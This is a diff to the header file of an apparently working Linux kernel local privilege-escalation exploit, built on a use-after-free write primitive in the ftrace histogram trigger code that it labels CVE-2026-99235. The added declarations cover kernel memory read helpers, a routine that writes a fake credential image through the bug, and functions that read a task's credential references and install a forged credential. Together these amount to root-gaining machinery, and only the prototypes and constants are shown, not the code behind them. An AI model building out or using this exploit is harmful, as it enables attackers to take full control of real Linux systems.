@@ -67,6 +67,11 @@
  * sizeof(struct hist_trigger_data) = 2024 B). */
 #define PAYLOAD_LEN 1600UL
 
+/* Fake credential embedded in the first cred write's payload (0x400..0x4AF,
+ * the unused gap between the fake ftrace_event_field and the strings). */
+#define CRED_OFF 0x400UL
+#define CRED_IMAGE_LEN 0xB0U
+
 /* Hold-and-capture reclaim (ported from the 5.15.197 engine). */
 #define CAPTURE_MAX_CHILDREN 8
 #define CAPTURE_PARENT_PAIRS 4
@@ -141,6 +146,16 @@ static inline int is_writable(unsigned long long runtime, unsigned long long sli
 #endif
 }
 
+/* State shared between the parent and the forked write children. */
+struct cve_shared {
+    unsigned long long fp;          /* power event_file (stable per boot) */
+    unsigned long long last_pay;    /* last successful write's H1 slot */
+    int kfast_ready;
+    int kfast_parent_tid;
+};
+struct cve_shared *cve_shared(void);
+void cve_shared_init(void);
+
 /* trace.c */
 void ring_grow(int kb);
 void ring_restore(void);
@@ -159,16 +174,33 @@ int kread_batch(unsigned long long addr, unsigned char out[KR_FIELDS]);
 int kread64(unsigned long long addr, unsigned long long *out);
 int kread_bytes(unsigned long long addr, unsigned char *out, int len);
 int kread_str(unsigned long long addr, char *out, int len);
+int kread_many64(const unsigned long long *addrs, unsigned long long *out, int n);
+int kfast_active(void);
+int kfast_try_enable(void);
+void kread_prepare(void);
+void kread_after_fork(void);
+void kread_close_fds(void);
+void kread_cleanup(void);
 void clean_hbv_hist(void);
+
+int pfast_setup(unsigned long long addr);
+int pfast_read64(unsigned long long *out);
+void pfast_cleanup(void);
 
 /* cve.c - the CVE-2026-99235 UAF write primitive */
 int hist_write8(unsigned long long target, unsigned long long value,
                 const char *tag, int verify);
+int hist_write8_fakecred(unsigned long long target,
+                         const unsigned char *cred_img,
+                         unsigned long long *pay_out, const char *tag);
 int hist_arm_oktf(unsigned long long slide);
 int cve_leftover_check(void);
 int cve_prepare(void);
 
 /* cred.c */
+struct cred_refs {
+    unsigned long long security, user, user_ns, ucounts, group;
+};
 int scan_cred(const unsigned char *b, size_t n, int pid,
               unsigned long long *site_out, unsigned long long *ptr_out);
 int scan_task(const unsigned char *b, size_t n, int pid,
@@ -176,7 +208,8 @@ int scan_task(const unsigned char *b, size_t n, int pid,
 int discover_cred(int cpu, unsigned char *raw, size_t cap,
                   pid_t *out_pid, int *out_go, int *out_st,
                   unsigned long long *out_cred, unsigned long long *out_task);
-int patch_cred(unsigned long long cred);
+int read_cred_refs(unsigned long long cred, struct cred_refs *out);
+int install_fake_cred(unsigned long long task, const struct cred_refs *refs);
 
 /* vr.c */
 int vr_disarm(unsigned long long task, unsigned long long slide);
